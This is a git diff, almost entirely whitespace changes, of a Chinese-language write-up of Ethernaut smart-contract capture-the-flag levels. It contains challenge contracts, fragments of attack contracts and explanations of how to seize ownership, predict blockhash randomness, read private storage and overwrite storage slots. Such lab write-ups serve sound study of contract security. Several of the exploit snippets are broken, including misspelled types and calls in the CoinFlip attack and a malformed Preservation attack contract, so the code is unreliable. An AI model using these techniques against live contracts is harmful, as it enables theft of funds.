@@ -85,7 +85,6 @@ function getContribution() public view returns (uint) {
     owner = msg.sender;
   }
 }
-
 ```
 
  这道题的目标是获取合约的所有权，然后将余额减少到0
@@ -102,9 +101,9 @@ receive() external payable {
 
 ### 解题步骤
 
-1.调用contribute函数  
-2.利用Transact调用receive修改owner  
-3.调用withdraw进行取款  
+1.调用contribute函数
+2.利用Transact调用receive修改owner
+3.调用withdraw进行取款
 
 ### 心得体会
 
@@ -135,12 +134,12 @@ contract Fallout {
   }
 
   modifier onlyOwner {
-	        require(
-	            msg.sender == owner,
-	            "caller is not the owner"
-	        );
-	        _;
-	    }
+            require(
+                msg.sender == owner,
+                "caller is not the owner"
+            );
+            _;
+        }
 
   function allocate() public payable {
     allocations[msg.sender] = allocations[msg.sender].add(msg.value);
@@ -254,25 +253,24 @@ contract CoinFlip {
 
 ```solidity
 contract Hack{
-	CoinFile private immutable target;
+    CoinFile private immutable target;
         uint256 FACTOR = 57896044618658097711785492504343953926634992332820282019728792003956564819968;
-	constructor(address _target) {
-		target = CoinFlip(_target);
+    constructor(address _target) {
+        target = CoinFlip(_target);
 
-	}
-	function flip() external {
-		bool guess = _guess;
-		require( target.flie(guess),"guess failed");
-	}
-	function _guess() private view returns(bool){
-		uint256 blockValue = uint256(blockhash(block.number - 1));
-		uint256 coinFlip = blockValue / FACTOR;
+    }
+    function flip() external {
+        bool guess = _guess;
+        require( target.flie(guess),"guess failed");
+    }
+    function _guess() private view returns(bool){
+        uint256 blockValue = uint256(blockhash(block.number - 1));
+        uint256 coinFlip = blockValue / FACTOR;
                 bool side = coinFlip == 1 ? true : false;
-		return side;
+        return side;
 
-	}
+    }
 }
-
 ```
 
 ### 心得
@@ -492,7 +490,7 @@ contract Delegation {
 **解题关键**
 
 ```solidity
- (bool result,) = address(delegate).delegatecall(msg.data);
+(bool result,) = address(delegate).delegatecall(msg.data);
 ```
 
 ### 心得
@@ -519,7 +517,6 @@ contract Force {/*
  (______)__m_m)
 
 */}
-
 ```
 
 **解决代码**
@@ -618,7 +615,7 @@ contract King {
   address public owner;
 
   constructor() payable {
-    owner = msg.sender;  
+    owner = msg.sender;
     king = msg.sender;
     prize = msg.value;
   }
@@ -723,7 +720,6 @@ contract Reentrance {
 
   receive() external payable {}
 }
-
 ```
 
 **解决代码**
@@ -828,7 +824,6 @@ contract Elevator {
     }
   }
 }
-
 ```
 
 **解决代码**
@@ -918,7 +913,6 @@ contract Privacy {
       ^`*.,*'^`*.,*'^`*.,*'^`*.,*'^`*.,*'^`*.,*'^`*.,*'^`*.,*'  UU  UU
   */
 }
-
 ```
 
 **解决代码**
@@ -967,7 +961,7 @@ interface IPrivacy {
 2.如何去获取到这个值，其实这个与我们前面写到的**Vault** 考点一样，我们依然可以通过web3.0来获取他的值
 3.但是这道题的关键是在于我们需要了解到智能合约中状态变量是如何储存的，才能获取到他的值
 4.打开控制台输入addr = "0xF0Bea74fD87326a553a49E19dd3C9eF876Ac2bde"
-data = await web3.eth.getStorageAt(addr, 5) **查询存储在第五个位置的数据**  
+data = await web3.eth.getStorageAt(addr, 5) **查询存储在第五个位置的数据**
 key = data.slice(0, 2 + 2*16）**转化为bytes16**
 
 **解题关键**
@@ -985,7 +979,7 @@ function unlock(bytes16 _key) public {
 拿我们这道题举例子
 第一个变量是bool类型，所以他将被储存在地0个位置上面
 每个位置最多容纳32个字节
-第二个变量是uint256,他是32个字节，所以他被储存在地一个位置上面  
+第二个变量是uint256,他是32个字节，所以他被储存在地一个位置上面
 接下来的uint8,uint8,uint16 他们都储存在第二个位置上面
 对于固定大小的数组，这些数组将会使用下一个位置，也就是三个位置开始，但是因为他们每个都是32个字节所以，这个数值总共需要三个位置来储存，也就是3，4，5
 
@@ -1031,7 +1025,6 @@ contract GatekeeperOne {
     return true;
   }
 }
-
 ```
 
 **解决代码**
@@ -1097,7 +1090,6 @@ contract GatekeeperOne {
 **解题关键**
 
 ```solidity
-
 ```
 
 ### 心得
@@ -1138,7 +1130,6 @@ contract GatekeeperTwo {
     return true;
   }
 }
-
 ```
 
 **解决代码**
@@ -1166,8 +1157,8 @@ contract Hack {
 
         // max = 11...11
         // s ^ key = max
-        // s ^ s ^ key = s ^ max 
-        //         key = s ^ max 
+        // s ^ s ^ key = s ^ max
+        //         key = s ^ max
         uint64 s = uint64(bytes8(keccak256(abi.encodePacked(address(this)))));
         uint64 k = type(uint64).max ^ s;
         bytes8 key = bytes8(k);
@@ -1179,7 +1170,7 @@ contract Hack {
 ### 解题思路以及步骤
 
 1.这道题要求我们注册成为通行证，然后完成任务
-2.在解题关键里面有三个要求 
+2.在解题关键里面有三个要求
 **gateOne**:解决这个很简单，我们只需要写一个合约去调用这个这个函数就可以满足要求
 **gateTwo**:第二个 修饰器的目的是在修饰的函数执行前检查调用者是否为外部账户而不是合约。如果调用者是合约（extcodesize 不为 0），则会触发 require 异常，阻止函数的执行，所以我们在攻击合约的构造函数里面进行调用就可以满足条件了
 **gateThree**:看起来复杂的很多，我们把他分为两块
@@ -1203,10 +1194,10 @@ uint64 s = uint64(bytes8(keccak256(abi.encodePacked(msg.sender))));
   得到我们的答案
   max = 11...11
   s ^ key = max
-  s ^ s ^ key = s ^ max 
-  key = s ^ max 
+  s ^ s ^ key = s ^ max
+  key = s ^ max
 
-得到我们的答案 
+得到我们的答案
 uint64 = s ^ type(uint64).max);
 ```
 
@@ -1236,9 +1227,9 @@ modifier gateOne() {
 1.关于
 
 ```solidity
- assembly { x := extcodesize(caller()) }
-    require(x == 0);
-    _;
+assembly { x := extcodesize(caller()) }
+   require(x == 0);
+   _;
 ```
 
 如何去解决问题，了解到通过构造函数就可以满足条件
@@ -1266,7 +1257,7 @@ import 'openzeppelin-contracts-08/token/ERC20/ERC20.sol';
   uint256 public INITIAL_SUPPLY;
   address public player;
 
-  constructor(address _player) 
+  constructor(address _player)
   ERC20('NaughtCoin', '0x0') {
     player = _player;
     INITIAL_SUPPLY = 1000000 * (10**uint256(decimals()));
@@ -1288,8 +1279,8 @@ import 'openzeppelin-contracts-08/token/ERC20/ERC20.sol';
     } else {
      _;
     }
-  } 
-} 
+  }
+}
 ```
 
 **解决代码**
@@ -1350,17 +1341,17 @@ pragma solidity ^0.8.0;
 
 contract Preservation {
 
-  // public library contracts 
+  // public library contracts
   address public timeZone1Library;
   address public timeZone2Library;
-  address public owner; 
+  address public owner;
   uint storedTime;
   // Sets the function signature for delegatecall
   bytes4 constant setTimeSignature = bytes4(keccak256("setTime(uint256)"));
 
   constructor(address _timeZone1LibraryAddress, address _timeZone2LibraryAddress) {
-    timeZone1Library = _timeZone1LibraryAddress; 
-    timeZone2Library = _timeZone2LibraryAddress; 
+    timeZone1Library = _timeZone1LibraryAddress;
+    timeZone2Library = _timeZone2LibraryAddress;
     owner = msg.sender;
   }
 
@@ -1378,14 +1369,13 @@ contract Preservation {
 // Simple library contract to set the time
 contract LibraryContract {
 
-  // stores a timestamp 
-  uint storedTime;  
+  // stores a timestamp
+  uint storedTime;
 
   function setTime(uint _time) public {
     storedTime = _time;
   }
 }
-
 ```
 
 **解决代码**
@@ -1431,16 +1421,15 @@ contract Hack {
   address public timeZone1Library;
   address public timeZone2Library;
 
-  timeZone1Library = _timeZone1LibraryAddress; 
-  timeZone2Library = _timeZone2LibraryAddress; 
+  timeZone1Library = _timeZone1LibraryAddress;
+  timeZone2Library = _timeZone2LibraryAddress;
 
   contract LibraryContract {
-  uint storedTime;  
+  uint storedTime;
   function setTime(uint _time) public {
     storedTime = _time;
   }
 }
-
 ```
 
 ### 心得
@@ -1483,7 +1472,7 @@ contract SimpleToken {
   }
 
   // allow transfers of tokens
-  function transfer(address _to, uint _amount) public { 
+  function transfer(address _to, uint _amount) public {
     require(balances[msg.sender] >= _amount);
     balances[msg.sender] = balances[msg.sender] - _amount;
     balances[_to] = _amount;
@@ -1526,8 +1515,8 @@ contract Dev {
 3.我们可以计算合约的地址
 
 ```solidity
- 以太坊的合约地址是通过其创建者的地址，nonce和创建者发送的交易数量来确定的 
- bytes32 hash = keccak256(abi.encodePacked(bytes1(0xd6), bytes1(0x94), sender, bytes1(0x01)));
+以太坊的合约地址是通过其创建者的地址，nonce和创建者发送的交易数量来确定的
+bytes32 hash = keccak256(abi.encodePacked(bytes1(0xd6), bytes1(0x94), sender, bytes1(0x01)));
 ```
 
 **解题关键**
@@ -1562,7 +1551,6 @@ contract MagicNum {
     solver = _solver;
   }
 }
-
 ```
 
 **解决代码**
@@ -1601,7 +1589,6 @@ contract Hack {
 **解题关键**
 
 ```solidity
-
 ```
 
 ### 心得
@@ -1667,10 +1654,10 @@ contract Hack {
 
     // slot where array element is stored = keccak256(slot)) + index
     // h = keccak256(1)
-    slot h + 0 - codex[0] 
-    slot h + 1 - codex[1] 
-    slot h + 2 - codex[2] 
-    slot h + 3 - codex[3] 
+    slot h + 0 - codex[0]
+    slot h + 1 - codex[1]
+    slot h + 2 - codex[2]
+    slot h + 3 - codex[3]
 
     Find i such that
     slot h + i = slot 0
@@ -1705,7 +1692,6 @@ contract Hack {
 function retract() contacted public {
     codex.length--;
   }
-
 ```
 
 ### 心得
@@ -1713,31 +1699,29 @@ function retract() contacted public {
 关于
 
 ```solidity
+ storage
+ slot 0 - owner (20 bytes), contact (1 byte)
+ //在最开始的时候，owner为20字节，因为没有超过32字节所有储存在了第0个slot中，下一个是contact它是布尔类型，占一个字节，所以它也会被放在第0个slot中
 
-    storage
-    slot 0 - owner (20 bytes), contact (1 byte)
-    //在最开始的时候，owner为20字节，因为没有超过32字节所有储存在了第0个slot中，下一个是contact它是布尔类型，占一个字节，所以它也会被放在第0个slot中
+ slot 1 - length of the array codex
+ // slot 1中放入的是名字为codex的32字节的数组，对于数组，他会声明数组的地方储存数组的长度，所以这里会放入数组codex的名称
 
-    slot 1 - length of the array codex
-    // slot 1中放入的是名字为codex的32字节的数组，对于数组，他会声明数组的地方储存数组的长度，所以这里会放入数组codex的名称
+slot where array element is stored = keccak256(slot)) + index
+// 数组元素实际上储存是从keccak256开始，这个位置是数组声明的哈希地址
+ // h = keccak256(1)
+ slot h + 0 - codex[0]
+ slot h + 1 - codex[1]
+ slot h + 2 - codex[2]
+ slot h + 3 - codex[3]
 
-   slot where array element is stored = keccak256(slot)) + index
-   // 数组元素实际上储存是从keccak256开始，这个位置是数组声明的哈希地址 
-    // h = keccak256(1)
-    slot h + 0 - codex[0] 
-    slot h + 1 - codex[1] 
-    slot h + 2 - codex[2] 
-    slot h + 3 - codex[3] 
+ ····
+ slot h + 2**256 -1   - codex[2**256-1]
+ 在智能合约中有，2**256个状态槽，然后codex占用了2**256个槽，但是我们已经使用过其中的两个了即solt0和solt1这两个，这意味着有一些状态槽点部分不得不与solt0和solt1相互重叠
 
-    ····
-    slot h + 2**256 -1   - codex[2**256-1]
-    在智能合约中有，2**256个状态槽，然后codex占用了2**256个槽，但是我们已经使用过其中的两个了即solt0和solt1这两个，这意味着有一些状态槽点部分不得不与solt0和solt1相互重叠
-
-    Find i such that
-    slot h + i = slot 0
-    h + i = 0 so i = 0 - h
-    //所以，如果我们能够找到一个索引i,使得slot H+i重叠到slot0,那么我们就可以覆盖
-
+ Find i such that
+ slot h + i = slot 0
+ h + i = 0 so i = 0 - h
+ //所以，如果我们能够找到一个索引i,使得slot H+i重叠到slot0,那么我们就可以覆盖
 ```
 
 的状态变量的变化的一些理解，在注解里面
@@ -1782,7 +1766,6 @@ contract Denial {
         return address(this).balance;
     }
 }
-
 ```
 
 **解决代码**
@@ -1817,8 +1800,8 @@ contract Hack {
 **解题关键**
 
 ```solidity
-  partner.call{value:amzuntToSend}("");
-   payable(owner).transfer(amountToSend);
+partner.call{value:amzuntToSend}("");
+ payable(owner).transfer(amountToSend);
 ```
 
 ### 心得
